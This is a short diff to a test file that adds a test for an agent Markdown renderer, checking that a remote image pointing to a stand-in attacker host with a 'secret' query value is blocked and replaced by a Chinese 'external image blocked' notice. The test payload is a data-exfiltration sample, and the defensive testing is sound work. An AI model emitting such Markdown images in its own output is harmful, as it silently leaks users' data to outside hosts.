@@ -131,4 +131,12 @@ describe("AgentMarkdown safety", () => {
     expect(html).toContain("group:101");
     expect(html).toContain("weibo-im-context");
   });
+
+  it("blocks automatic remote Markdown image rendering to prevent silent exfiltration", () => {
+    const html = render("![steal](https://evil.example/pixel.png?data=secret)");
+
+    expect(html).not.toMatch(/<img/i);
+    expect(html).not.toContain("evil.example");
+    expect(html).toContain("已拦截外链图片");
+  });
 });
